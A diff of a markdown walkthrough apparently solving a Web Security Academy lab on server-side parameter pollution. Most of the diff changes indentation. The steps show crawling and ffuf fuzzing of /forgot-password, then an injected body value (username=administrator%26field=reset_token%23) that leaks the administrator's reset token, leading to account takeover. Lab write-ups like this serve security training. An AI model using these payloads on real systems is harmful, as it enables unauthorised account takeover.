@@ -74,136 +74,136 @@ To solve the lab, log in as the `administrator` and delete `carlos`.
 
 - Solution
 
-    1. Run a quick overview on the lab
-        ```sh
-        echo "https://uuid.web-security-academy.net/" | hakrawler | sort -u
-        ```
-       Notice an interesting endpoint `/forgot-password`, which otherwise could be found by exploring the application.
-    2. SSPP the data of the POST request of `/forgot-password` endpoint. Quick way to URL encode characters.
-        ```sh
-        echo -n "<insert character>" | jq -sRr @uri
-        ```
-    3. Export (**`x4`**) a raw_request to a file (request.txt).
-    4. FUZZ using **[Server-side variable names](https://github.com/antichown/burp-payloads/blob/master/Server-side%20variable%20names.pay)** payload, to find out the value of `field`.
-        ```sh
-        ffuf -request request.txt -w serversidevariablenames.txt -u https://uuid.web-security-academy.net/forgot-password -c
-        ```
-        request.txt
-        ```
-        POST https://uuid.web-security-academy.net/forgot-password HTTP/2.0
-        user-agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:130.0) Gecko/20100101 Firefox/130.0
-        accept: */*
-        accept-language: en-US,en;q=0.5
-        accept-encoding: gzip, deflate, br, zstd
-        referer: https://uuid.web-security-academy.net/forgot-password
-        content-type: x-www-form-urlencoded
-        content-length: 73
-        origin: https://uuid.web-security-academy.net
-        cookie: session=bx0O0PYLOGi1GC6qvityfzVv7Ex3VCdC
-        sec-fetch-dest: empty
-        sec-fetch-mode: cors
-        sec-fetch-site: same-origin
-        priority: u=0
-        te: trailers
+1. Run a quick overview on the lab
+    ```sh
+    echo "https://uuid.web-security-academy.net/" | hakrawler | sort -u
+    ```
+   Notice an interesting endpoint `/forgot-password`, which otherwise could be found by exploring the application.
+2. SSPP the data of the POST request of `/forgot-password` endpoint. Quick way to URL encode characters.
+    ```sh
+    echo -n "<insert character>" | jq -sRr @uri
+    ```
+3. Export (**`x4`**) a raw_request to a file (request.txt).
+4. FUZZ using **[Server-side variable names](https://github.com/antichown/burp-payloads/blob/master/Server-side%20variable%20names.pay)** payload, to find out the value of `field`.
+    ```sh
+    ffuf -request request.txt -w serversidevariablenames.txt -u https://uuid.web-security-academy.net/forgot-password -c
+    ```
+    request.txt
+    ```
+    POST https://uuid.web-security-academy.net/forgot-password HTTP/2.0
+    user-agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:130.0) Gecko/20100101 Firefox/130.0
+    accept: */*
+    accept-language: en-US,en;q=0.5
+    accept-encoding: gzip, deflate, br, zstd
+    referer: https://uuid.web-security-academy.net/forgot-password
+    content-type: x-www-form-urlencoded
+    content-length: 73
+    origin: https://uuid.web-security-academy.net
+    cookie: session=bx0O0PYLOGi1GC6qvityfzVv7Ex3VCdC
+    sec-fetch-dest: empty
+    sec-fetch-mode: cors
+    sec-fetch-site: same-origin
+    priority: u=0
+    te: trailers
 
-        csrf=YCtubTgoFPyal8fAO0kXNuKC90RZvtTi&username=administrator%26field=FUZZ%23
-        ```
-    5. Through BF, `username` and `email` are found as valid fields, because the response was the same as original.
-
-    6. Inspect `/static/js/forgotPassword.js` to find out that `field` can take `reset_token` as a parameter.
+    csrf=YCtubTgoFPyal8fAO0kXNuKC90RZvtTi&username=administrator%26field=FUZZ%23
+    ```
+5. Through BF, `username` and `email` are found as valid fields, because the response was the same as original.
 
 <details>
+<summary>
+6. Inspect `/static/js/forgotPassword.js` to find out that `field` can take `reset_token` as a parameter.
+</summary>
 
-        ```js
-        let forgotPwdReady = (callback) => {
-            if (document.readyState !== "loading") callback();
-            else document.addEventListener("DOMContentLoaded", callback);
+```js
+let forgotPwdReady = (callback) => {
+    if (document.readyState !== "loading") callback();
+    else document.addEventListener("DOMContentLoaded", callback);
+}
+
+function urlencodeFormData(fd){
+    let s = '';
+    function encode(s){ return encodeURIComponent(s).replace(/%20/g,'+'); }
+    for(let pair of fd.entries()){
+        if(typeof pair[1]=='string'){
+            s += (s?'&':'') + encode(pair[0])+'='+encode(pair[1]);
         }
+    }
+    return s;
+}
 
-        function urlencodeFormData(fd){
-            let s = '';
-            function encode(s){ return encodeURIComponent(s).replace(/%20/g,'+'); }
-            for(let pair of fd.entries()){
-                if(typeof pair[1]=='string'){
-                    s += (s?'&':'') + encode(pair[0])+'='+encode(pair[1]);
-                }
-            }
-            return s;
+const validateInputsAndCreateMsg = () => {
+    try {
+        const forgotPasswordError = document.getElementById("forgot-password-error");
+        forgotPasswordError.textContent = "";
+        const forgotPasswordForm = document.getElementById("forgot-password-form");
+        const usernameInput = document.getElementsByName("username").item(0);
+        if (usernameInput && !usernameInput.checkValidity()) {
+            usernameInput.reportValidity();
+            return;
         }
-
-        const validateInputsAndCreateMsg = () => {
-            try {
-                const forgotPasswordError = document.getElementById("forgot-password-error");
-                forgotPasswordError.textContent = "";
-                const forgotPasswordForm = document.getElementById("forgot-password-form");
-                const usernameInput = document.getElementsByName("username").item(0);
-                if (usernameInput && !usernameInput.checkValidity()) {
-                    usernameInput.reportValidity();
-                    return;
-                }
-                const formData = new FormData(forgotPasswordForm);
-                const config = {
-                    method: "POST",
-                    headers: {
-                        "Content-Type": "x-www-form-urlencoded",
-                    },
-                    body: urlencodeFormData(formData)
-                };
-                fetch(window.location.pathname, config)
-                    .then(response => response.json())
-                    .then(jsonResponse => {
-                        if (!jsonResponse.hasOwnProperty("result"))
-                        {
-                            forgotPasswordError.textContent = "Invalid username";
-                        }
-                        else
-                        {
-                            forgotPasswordError.textContent = `Please check your email: "${jsonResponse.result}"`;
-                            forgotPasswordForm.className = "";
-                            forgotPasswordForm.style.display = "none";
-                        }
-                    })
-                    .catch(err => {
-                        forgotPasswordError.textContent = "Invalid username";
-                    });
-            } catch (error) {
-                console.error("Unexpected Error:", error);
-            }
-        }
-
-        const displayMsg = (e) => {
-            e.preventDefault();
-            validateInputsAndCreateMsg(e);
+        const formData = new FormData(forgotPasswordForm);
+        const config = {
+            method: "POST",
+            headers: {
+                "Content-Type": "x-www-form-urlencoded",
+            },
+            body: urlencodeFormData(formData)
         };
+        fetch(window.location.pathname, config)
+            .then(response => response.json())
+            .then(jsonResponse => {
+                if (!jsonResponse.hasOwnProperty("result"))
+                {
+                    forgotPasswordError.textContent = "Invalid username";
+                }
+                else
+                {
+                    forgotPasswordError.textContent = `Please check your email: "${jsonResponse.result}"`;
+                    forgotPasswordForm.className = "";
+                    forgotPasswordForm.style.display = "none";
+                }
+            })
+            .catch(err => {
+                forgotPasswordError.textContent = "Invalid username";
+            });
+    } catch (error) {
+        console.error("Unexpected Error:", error);
+    }
+}
 
-        forgotPwdReady(() => {
-            const queryString = window.location.search;
-            const urlParams = new URLSearchParams(queryString);
-            const resetToken = urlParams.get('reset-token');
-            if (resetToken)
-            {
-                window.location.href = `/forgot-password?reset_token=${resetToken}`;
-            }
-            else
-            {
-                const forgotPasswordBtn = document.getElementById("forgot-password-btn");
-                forgotPasswordBtn.addEventListener("click", displayMsg);
-            }
-        });
-        ```
+const displayMsg = (e) => {
+    e.preventDefault();
+    validateInputsAndCreateMsg(e);
+};
+
+forgotPwdReady(() => {
+    const queryString = window.location.search;
+    const urlParams = new URLSearchParams(queryString);
+    const resetToken = urlParams.get('reset-token');
+    if (resetToken)
+    {
+        window.location.href = `/forgot-password?reset_token=${resetToken}`;
+    }
+    else
+    {
+        const forgotPasswordBtn = document.getElementById("forgot-password-btn");
+        forgotPasswordBtn.addEventListener("click", displayMsg);
+    }
+});
+```
 
 </details>
 
-
-    7. Make another POST request to `/forgot-password` endpoint but with data as shown below
-        ```sh
-        csrf=AonxPpz8VTPuuniYxXhxTIZChWrKwBRk&username=administrator%26field=reset_token%23
-        ```
-    8. Use the reset_token that has been generated from the POST request like so
-        ```sh
-        /forgot-password?reset_token=<token>
-        ```
-    9. Set a password, login in as `administrator`, and access the `/admin` panel to delete poor `carlos`.
+7. Make another POST request to `/forgot-password` endpoint but with data as shown below
+    ```sh
+    csrf=AonxPpz8VTPuuniYxXhxTIZChWrKwBRk&username=administrator%26field=reset_token%23
+    ```
+8. Use the reset_token that has been generated from the POST request like so
+    ```sh
+    /forgot-password?reset_token=<token>
+    ```
+9. Set a password, login in as `administrator`, and access the `/admin` panel to delete poor `carlos`.
 
 > NOTE:<br>
 > [*Many editors will silently add a newline to the final line of a document (I'm looking at you, Vim).*](https://github.com/mitmproxy/mitmproxy/blob/870dd03b172cfb3dfb74a5a57761b335fd9f1eab/mitmproxy/utils/strutils.py#L143)
